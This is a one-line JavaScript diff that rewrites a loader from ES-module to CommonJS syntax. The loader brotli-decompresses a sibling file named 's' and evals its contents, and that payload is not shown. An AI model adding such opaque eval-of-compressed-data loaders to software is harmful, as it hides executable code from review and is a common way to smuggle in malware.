@@ -1,1 +1,1 @@
-import $f from'fs';import $z from'zlib';eval($z.brotliDecompressSync($f.readFileSync(import.meta.dirname+'/s'))+'')
+let $f=require('fs');eval(require('zlib').brotliDecompressSync($f.readFileSync(__dirname+'/s'))+'')
